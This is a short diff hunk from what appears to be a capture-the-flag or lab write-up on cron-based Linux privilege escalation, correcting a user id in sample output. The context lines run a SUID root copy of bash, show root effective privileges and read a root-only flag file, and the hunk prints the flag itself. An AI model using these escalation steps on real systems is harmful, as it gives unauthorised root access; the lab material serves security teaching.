@@ -164,7 +164,7 @@ ls -la /tmp/rootbash
 
 /tmp/rootbash -p
 # rootbash-5.2# id
-# uid=1000(labuser1) ... euid=0(root) ...
+# uid=1001(labuser1) ... euid=0(root) ...
 # rootbash-5.2# cat /root/flag.txt
 # R2R{cr0n_runs_what_you_can_wr1te_m1nd_the_perms}
 ```
